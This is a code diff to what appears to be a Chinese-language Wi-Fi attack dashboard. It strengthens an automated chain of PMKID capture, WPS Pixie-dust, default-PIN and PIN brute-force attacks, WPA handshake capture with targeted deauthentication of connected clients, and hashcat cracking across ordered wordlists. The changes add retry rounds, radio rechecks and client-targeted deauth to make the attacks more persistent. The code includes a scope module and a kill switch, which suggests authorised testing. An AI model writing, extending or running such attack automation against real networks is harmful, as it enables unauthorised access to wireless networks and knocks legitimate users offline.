@@ -63,7 +63,12 @@ from .chains import (ChainRunner, ParallelRunner, WORDLIST,
                      DEFAULT_WPS_PINS, wps_brute_command,
                      injection_test_command, parse_injection_output,
                      write_deauth_clients_file,
-                     airodump_command, airodump_hop_command)
+                     airodump_command, airodump_hop_command,
+                     RETRY_LIMITS, HANDSHAKE_WINDOW_S,
+                     CLIENT_CHECK_INTERVAL_S, DEAUTH_MIN_INTERVAL_S,
+                     retry_decision, clients_for_bssid,
+                     signal_warning, step_conclusion,
+                     wordlist_candidates)
 from .scope import Scope
 from .state import TaskStore
 
@@ -511,6 +516,7 @@ class Dashboard:
         self.parallel = ParallelRunner()
         # platform-complete-v1: cancel/restore/idempotency state
         self._cancel_events: dict[int, threading.Event] = {}
+        self._step_conclusions: dict[int, list[str]] = {}  # attack-persist-v1
         self._done_reported: set[int] = set()
         self._progress_last: dict[int, float] = {}
         self._scan_generation = 0
@@ -2436,7 +2442,8 @@ class Dashboard:
                                 iface=self._monitor_iface),
                 timeout_s=120, parser=parse_reaver_line)
             out = self._wps_outcome(tid, q, res["parsed"], res, "默认 PIN")
-            if out["kind"] in ("cracked", "wps_locked", "cancelled"):
+            if out["kind"] in ("cracked", "wps_locked",
+                               "wps_rate_limited", "cancelled"):  # attack-persist-v1
                 return out
         return _outcome("失败", "默认 PIN 全部未中", "failed", tid=tid)
 
@@ -2451,11 +2458,18 @@ class Dashboard:
 
     def _run_auto(self, tid, ap, runner, q, cancel=None,
                   backend="aireplay-ng"):
-        """platform-complete-v1: structured outcomes; only cracked
-        (or cancel) ends the chain — hash exhausted continues to
-        PIN brute; WPS locked skips remaining WPS steps; every
-        step exception is logged and the chain continues."""
+        """platform-complete-v1 + attack-persist-v1: PMKID/Pixie/握手 multi-round retry
+        with radio+channel recheck between rounds; WPS locked or
+        rate-limited skips remaining WPS steps; every round ends
+        with one clean conclusion line (also kept for the evidence
+        pack); cancel / Kill Switch stops immediately."""
         cancel = cancel or threading.Event()
+        conclusions = self._step_conclusions.setdefault(tid, []) \
+            if hasattr(self, "_step_conclusions") else []
+        warn = signal_warning(ap.get("power"))
+        if warn:
+            q.put(("log", f"自动链：{ap.get('ssid', '')} {warn}"))
+            conclusions.append(f"结论：信号检查 → {warn}")
         steps = []
         ok_pmkid, _ = pmkid_tools_present()
         if ok_pmkid:
@@ -2463,14 +2477,15 @@ class Dashboard:
                 tid, ap, runner, q, cancel=cancel)))
         else:
             q.put(("log", "自动链：PMKID 工具缺失，跳过这一步。"))
+            conclusions.append("结论：PMKID → 跳过（工具缺失）")
         steps += [
             ("Pixie", lambda: self._run_wps(tid, ap, runner, q,
                                             cancel=cancel)),
             ("默认PIN", lambda: self._run_wps_default_pins(
                 tid, ap, runner, q, cancel=cancel)),
             ("握手", lambda: self._run_handshake(
-                tid, ap, runner, q, window_s=180, cancel=cancel,
-                backend=backend)),
+                tid, ap, runner, q, window_s=HANDSHAKE_WINDOW_S,
+                cancel=cancel, backend=backend)),
             ("PIN暴力", lambda: self._run_wps_brute(
                 tid, ap, runner, q, cancel=cancel)),
         ]
@@ -2480,36 +2495,85 @@ class Dashboard:
         for name, fn in steps:
             if cancel.is_set() or self.killswitch.is_locked():
                 q.put(("log", "自动链中止：已取消或 Kill Switch 锁定。"))
+                conclusions.append("结论：自动链 → 取消")
                 return _outcome("失败", "自动链被取消", "cancelled",
                                 tid=tid)
             if wps_locked and name in wps_steps:
-                q.put(("log", f"自动链：WPS 已锁定，跳过 {name}。"))
+                q.put(("log", f"自动链：WPS 已锁定/限速，跳过 {name}，"
+                              "不耗时间。"))
+                conclusions.append(f"结论：{name} → 跳过（WPS 锁定/限速）")
                 continue
-            if name != "PMKID" and not self._ensure_radio_worker(
-                    q, ap.get("channel", 6)):
-                last = _outcome("失败", f"{name} 前射频未就绪",
-                                "radio_fail", tid=tid)
-                continue
-            q.put(("log", f"自动链：开始 {name}…"))
-            try:
-                out = fn()
-            except Exception as exc:
-                q.put(("log", f"自动链：{name} 异常 {exc!r}，继续下一步。"))
-                out = _outcome("失败", f"{name} 异常：{exc}",
-                               "exception", tid=tid)
-            if not isinstance(out, dict):
-                out = last
-            last = out
-            q.put(("log", f"自动链：{name} 结果 {out['status']}"
-                          f"（{out['note']}）"))
-            if out["kind"] == "wps_locked":
-                wps_locked = True
-            if out["kind"] in ("cracked", "cancelled"):
-                return out
+            limit = RETRY_LIMITS.get(name, 1)
+            for attempt in range(1, limit + 1):
+                if cancel.is_set() or self.killswitch.is_locked():
+                    q.put(("log", "自动链中止：已取消或 Kill Switch 锁定。"))
+                    conclusions.append("结论：自动链 → 取消")
+                    return _outcome("失败", "自动链被取消", "cancelled",
+                                    tid=tid)
+                if name != "PMKID" and not self._ensure_radio_worker(
+                        q, ap.get("channel", 6)):
+                    last = _outcome("失败", f"{name} 前射频未就绪",
+                                    "radio_fail", tid=tid)
+                    line = step_conclusion(name, last, attempt, limit)
+                    q.put(("log", line)); conclusions.append(line)
+                    break
+                q.put(("log", f"自动链：开始 {name}"
+                              f"（第 {attempt}/{limit} 轮）…"))
+                try:
+                    out = fn()
+                except Exception as exc:
+                    q.put(("log", f"自动链：{name} 异常 {exc!r}。"))
+                    out = _outcome("失败", f"{name} 异常：{exc}",
+                                   "exception", tid=tid)
+                if not isinstance(out, dict):
+                    out = last
+                last = out
+                line = step_conclusion(name, out, attempt, limit)
+                q.put(("log", line)); conclusions.append(line)
+                if out["kind"] in ("wps_locked", "wps_rate_limited"):
+                    wps_locked = True
+                if out["kind"] in ("cracked", "cancelled"):
+                    return out
+                again, why = retry_decision(name, attempt, out["kind"])
+                if not again:
+                    if limit > 1:
+                        q.put(("log", f"自动链：{name} 不再重试（{why}）。"))
+                    break
+                q.put(("log", f"自动链：{name} {why}，轮间复查信道/网卡…"))
+                if not self._recheck_radio(q, ap, cancel):
+                    q.put(("log", f"自动链：{name} 轮间射频复查失败，"
+                                  "停止重试，继续下一步。"))
+                    break
         return _outcome(
             "失败",
             f"自动链全部方法未破解（最后一步：{last['note']}）",
             "failed", tid=tid)
+
+    def _recheck_radio(self, q, ap, cancel) -> bool:
+        """attack-persist-v1: between retry rounds verify monitor
+        ready + target channel; rebuild via _ensure_radio_worker
+        when the monitor interface is gone."""
+        if cancel is not None and cancel.is_set():
+            return False
+        if self.killswitch.is_locked():
+            return False
+        try:
+            ch = int(ap.get("channel") or 6)
+        except (TypeError, ValueError):
+            ch = 6
+        ok, why = nic.channel_recheck(
+            ch, self._monitor_iface, self._attack_iface)
+        q.put(("log", f"轮间复查：信道 {ch} "
+                      f"{'PASS' if ok else 'FAIL'}（{why}）"))
+        if ok:
+            return True
+        if not self._ensure_radio_worker(q, ch):
+            return False
+        ok, why = nic.channel_recheck(
+            ch, self._monitor_iface, self._attack_iface)
+        q.put(("log", f"轮间复查（重建后）：信道 {ch} "
+                      f"{'PASS' if ok else 'FAIL'}（{why}）"))
+        return ok
 
     def _hand_card_back_to_nm(self) -> None:
         """platform-complete-v1: alias of restore_card."""
@@ -2531,7 +2595,11 @@ class Dashboard:
                 f"- 结果：{state}（{redact_line(note)}）",
                 f"- 握手文件：{task.get('handshake_file', '') or '无'}",
                 f"- 时间：{stamp}", "",
-                "## 日志尾部", "",
+                "## 每步结论（attack-persist-v1）", "",
+                *([redact_line(l) for l in
+                   getattr(self, "_step_conclusions", {}).get(
+                       task["id"], [])] or ["（无自动链结论行）"]),
+                "", "## 日志尾部", "",
                 *[redact_line(l) for l in self._log_lines[-80:]],
             ]
             with open(path, "w", encoding="utf-8") as fh:
@@ -2646,13 +2714,11 @@ class Dashboard:
                         result=f"拒绝：AP 数据过期（{age_text}）"):
                     self.log("拒绝审计写入失败。")
                 return
-            try:
-                power = int(ap.get("power") or 0)
-            except (TypeError, ValueError):
-                power = 0
-            if power and power <= -80:
-                self.log(f"信号警告：{ap['ssid']} {power}dBm 很弱，"
-                         "关联/deauth 可能无回应，建议靠近目标。")
+            # attack-persist-v1: weak signal warned + logged
+            # before anything runs, never silent hard-running.
+            warn = signal_warning(ap.get("power"))
+            if warn:
+                self.log(f"{ap['ssid']} {warn}")
         if method == "pmkid":
             ok2, reason2 = pmkid_tools_present()
             if not ok2:
@@ -2809,63 +2875,110 @@ class Dashboard:
         return self._wps_outcome(tid, q, res["parsed"], res, "WPS -p")
 
     def _run_wps(self, tid, ap, runner, q, cancel=None):
-        res = runner.run(
-            wps_command(ap["bssid"], str(ap["channel"]),
-                        iface=self._monitor_iface),
-            timeout_s=900, parser=parse_reaver_line)
-        return self._wps_outcome(tid, q, res["parsed"], res, "WPS")
+        """attack-persist-v1: association failure first rechecks
+        channel / rebuilds the monitor interface, then retries
+        once; locked / rate-limited returns at once so the auto
+        chain skips the remaining WPS steps."""
+        cancel = cancel or threading.Event()
+        out = None
+        for attempt in (1, 2):
+            res = runner.run(
+                wps_command(ap["bssid"], str(ap["channel"]),
+                            iface=self._monitor_iface),
+                timeout_s=900, parser=parse_reaver_line)
+            out = self._wps_outcome(tid, q, res["parsed"], res, "WPS")
+            if out["kind"] != "assoc_fail" or attempt == 2:
+                return out
+            if cancel.is_set() or self.killswitch.is_locked():
+                return out
+            q.put(("log", "WPS 关联失败：先复查信道/监听口，"
+                          "恢复后重试一次，不直接放弃。"))
+            if not self._recheck_radio(q, ap, cancel):
+                q.put(("log", "WPS 关联失败且射频复查未恢复，"
+                              "本轮到此为止。"))
+                return out
+        return out
 
     def _run_hashcat(self, tid, hc22000, runner, q, label,
                      cancel=None):
-        """platform-complete-v1: exhausted (rc=1) checked before
-        generic rc failure; --show registered + discarded log;
-        structured outcome, hash_exhausted does not end auto."""
-        if not os.path.exists(WORDLIST):
-            return _outcome("失败", "词表缺失：~/sage.policy.txt 不存在",
-                            "hash_exhausted", tid=tid)
-        res = runner.run(
-            hashcat_command(hc22000, session=f"vizcrack-{tid}"),
-            timeout_s=1800, parser=parse_hashcat_line)
-        parsed = res["parsed"]
-        recovered = parsed.get("recovered") or (0, 0)
-        cracked = (bool(parsed.get("psk")) or recovered[0] > 0
-                   or parsed.get("status") == "Cracked")
-        if cracked:
-            psk = parsed.get("psk")
-            if not psk:
-                show = ChainRunner(log_cb=lambda line: None,
-                                   cancel=cancel)
-                self.parallel.attach(tid, show)
-                try:
-                    show_res = show.run(hashcat_show_command(hc22000),
-                                        timeout_s=60,
-                                        parser=parse_hashcat_line)
-                    psk = show_res["parsed"].get("psk")
-                except Exception as exc:
-                    q.put(("log", f"hashcat --show 未取回 PSK：{exc!r}"))
-                finally:
-                    self.parallel.detach(tid, show)
-            if psk:
-                q.put(("psk", (tid, psk)))
-            q.put(("task_field", (tid, {"progress": 100.0})))
-            return _outcome("已破解",
-                            f"{label} 已破解：PSK 仅任务详情可见",
-                            "cracked", tid=tid)
-        if res.get("stopped"):
-            return _outcome("失败", f"{label} 被取消", "cancelled",
-                            tid=tid)
-        if parsed.get("exhausted"):
+        """platform-complete-v1 + attack-persist-v1: existing wordlists in order —
+        room-pattern/small first, giant lists last; exhausted on
+        one list moves to the next, cracked/cancelled/timeout
+        stops. No mask brute force added. Exhausted (rc=1)
+        checked before generic rc failure; --show registered +
+        discarded log."""
+        candidates = wordlist_candidates()
+        if not candidates:
             return _outcome(
-                "失败", "密码不在 sage.policy.txt：不要重跑 rockyou",
+                "失败",
+                "词表缺失：房间规律/sage.policy/大词表都不存在",
                 "hash_exhausted", tid=tid)
-        if res.get("timed_out"):
-            return _outcome("失败", f"{label} 超时", "timeout", tid=tid)
-        rc = res.get("rc")
-        if rc not in (None, 0):
-            return _outcome("失败", f"{label} 失败（rc={rc}）：看日志原文",
+        q.put(("log", "hashcat 词表顺序：" + " → ".join(
+            c["label"] for c in candidates)))
+        tried = []
+        for idx, cand in enumerate(candidates):
+            if cancel is not None and cancel.is_set():
+                return _outcome("失败", f"{label} 被取消",
+                                "cancelled", tid=tid)
+            tried.append(cand["label"])
+            q.put(("log", f"hashcat 跑词表：{cand['label']}"
+                          f"（{cand['path']}）"))
+            res = runner.run(
+                hashcat_command(hc22000, wordlist=cand["path"],
+                                session=f"vizcrack-{tid}-{idx}"),
+                timeout_s=1800, parser=parse_hashcat_line)
+            parsed = res["parsed"]
+            recovered = parsed.get("recovered") or (0, 0)
+            cracked = (bool(parsed.get("psk")) or recovered[0] > 0
+                       or parsed.get("status") == "Cracked")
+            if cracked:
+                psk = parsed.get("psk")
+                if not psk:
+                    show = ChainRunner(log_cb=lambda line: None,
+                                       cancel=cancel)
+                    self.parallel.attach(tid, show)
+                    try:
+                        show_res = show.run(
+                            hashcat_show_command(hc22000),
+                            timeout_s=60, parser=parse_hashcat_line)
+                        psk = show_res["parsed"].get("psk")
+                    except Exception as exc:
+                        q.put(("log",
+                               f"hashcat --show 未取回 PSK：{exc!r}"))
+                    finally:
+                        self.parallel.detach(tid, show)
+                if psk:
+                    q.put(("psk", (tid, psk)))
+                q.put(("task_field", (tid, {"progress": 100.0})))
+                return _outcome(
+                    "已破解",
+                    f"{label} 已破解（{cand['label']}）："
+                    "PSK 仅任务详情可见",
+                    "cracked", tid=tid)
+            if res.get("stopped"):
+                return _outcome("失败", f"{label} 被取消",
+                                "cancelled", tid=tid)
+            if parsed.get("exhausted"):
+                q.put(("log", f"hashcat：{cand['label']} 穷举未中，"
+                              "换下一份词表。"))
+                continue
+            if res.get("timed_out"):
+                return _outcome("失败", f"{label} 超时", "timeout",
+                                tid=tid)
+            rc = res.get("rc")
+            if rc not in (None, 0):
+                return _outcome(
+                    "失败",
+                    f"{label} 失败（rc={rc}，{cand['label']}）："
+                    "看日志原文",
+                    "failed", tid=tid)
+            return _outcome("失败", f"{label} 未破解：看日志原文",
                             "failed", tid=tid)
-        return _outcome("失败", f"{label} 未破解：看日志原文",
-                        "failed", tid=tid)
+        return _outcome(
+            "失败",
+            "密码不在已跑词表（" + "、".join(tried) +
+            "）：不要重跑 rockyou",
+            "hash_exhausted", tid=tid)
 
     def _task_tmp_dir(self, tid, kind):
         """platform-complete-v1: unique tmp dir per run."""
@@ -2885,8 +2998,33 @@ class Dashboard:
             q.put(("log", f"证据复制失败：{exc!r}，仍用 {path}"))
             return path
 
-    def _run_handshake(self, tid, ap, runner, q, window_s=90,
+    def _capture_clients(self, prefix, bssid):
+        """attack-persist-v1: clients of the target AP from the
+        live capture CSV plus the last scan snapshot."""
+        stations = list(getattr(self, "stations", []) or [])
+        csv_path = prefix + "-01.csv"
+        try:
+            with open(csv_path, encoding="utf-8",
+                      errors="replace") as fh:
+                _, cap_stations = parse_airodump_csv(fh.read())
+            stations += cap_stations
+        except OSError:
+            pass
+        seen, out = set(), []
+        for st in clients_for_bssid(stations, bssid):
+            mac = str(st.get("mac", "")).upper()
+            if mac and mac not in seen:
+                seen.add(mac)
+                out.append(st)
+        return out
+
+    def _run_handshake(self, tid, ap, runner, q, window_s=180,
                        cancel=None, backend="aireplay-ng"):
+        """attack-persist-v1: longer window (auto chain passes
+        HANDSHAKE_WINDOW_S=300); deauth only when the target AP
+        actually has associated clients, rechecked every
+        CLIENT_CHECK_INTERVAL_S from scan + capture CSV; with no
+        client it waits and says so instead of blind deauth."""
         cancel = cancel or threading.Event()
         work = self._task_tmp_dir(tid, "hs")
         prefix = os.path.join(work, "capture")
@@ -2896,10 +3034,6 @@ class Dashboard:
             return _outcome("失败", f"deauth 被拒：{exc}", "failed",
                             tid=tid)
         q.put(("log", f"deauth 后端：{backend}（{note}）"))
-        clients_file = None
-        deauth_cmds = deauth_commands(
-            backend, ap["bssid"], str(ap["channel"]),
-            iface=self._monitor_iface)
 
         def _deauth_during_capture():
             side = ChainRunner(
@@ -2908,16 +3042,38 @@ class Dashboard:
             self.parallel.attach(tid, side)
             try:
                 elapsed = 0
-                for at in (5, 60, 120):
-                    if at >= window_s:
-                        break
-                    if cancel.wait(at - elapsed):
+                last_deauth = -DEAUTH_MIN_INTERVAL_S
+                last_wait_log = -60
+                while elapsed < window_s:
+                    step = min(CLIENT_CHECK_INTERVAL_S,
+                               window_s - elapsed)
+                    if cancel.wait(step):
                         return
-                    elapsed = at
-                    for cmd in deauth_cmds:
+                    elapsed += step
+                    clients = self._capture_clients(
+                        prefix, ap["bssid"])
+                    if not clients:
+                        if elapsed - last_wait_log >= 60:
+                            last_wait_log = elapsed
+                            q.put(("log",
+                                   "握手等待：目标 AP 暂无已连客户端，"
+                                   "不发 deauth，继续等客户端上线"
+                                   f"（已等 {elapsed}/{window_s} 秒）。"))
+                        continue
+                    if elapsed - last_deauth < DEAUTH_MIN_INTERVAL_S:
+                        continue
+                    last_deauth = elapsed
+                    macs = [str(c.get("mac", "")) for c in clients]
+                    q.put(("log",
+                           f"握手：目标 AP 有 {len(macs)} 个已连客户端，"
+                           "发送定向 deauth 逼重连…"))
+                    for cmd in deauth_commands(
+                            backend, ap["bssid"],
+                            str(ap["channel"]),
+                            stations=macs,
+                            iface=self._monitor_iface):
                         if cancel.is_set():
                             return
-                        q.put(("log", "抓包进行中发送 deauth，逼客户端重连…"))
                         side.run(cmd, timeout_s=30)
             except Exception as exc:
                 q.put(("log", f"deauth 线程异常：{exc!r}"))
@@ -2940,7 +3096,7 @@ class Dashboard:
                 timeout_s=window_s)
         finally:
             runner.log_cb = saved_log_cb
-            side_thread.join(timeout=35)
+            side_thread.join(timeout=50)  # attack-persist-v1
         if cap_res.get("stopped") or cancel.is_set():
             return _outcome("失败", "握手抓包被取消", "cancelled",
                             tid=tid)
@@ -2949,10 +3105,11 @@ class Dashboard:
         if not _remove_stale_file(hc22000):
             q.put(("log", f"警告：旧文件删不掉 {hc22000}，结果可能受污染。"))
         if not cap:
-            return _outcome(
-                "失败",
-                "未抓到握手：确认客户端在线且有流量，重新 deauth 后再抓一次",
-                "failed", tid=tid)
+            clients = self._capture_clients(prefix, ap["bssid"])
+            note = ("未抓到握手：窗口内目标 AP 无已连客户端，"
+                    "等客户端上线再跑" if not clients else
+                    "未抓到握手：有客户端但未重连，下一轮再试")
+            return _outcome("失败", note, "failed", tid=tid)
         q.put(("task_field", (tid, {"handshake_file": cap})))
         if not shutil.which("hcxpcapngtool"):
             return _outcome("失败", "未装 hcxpcapngtool", "failed",
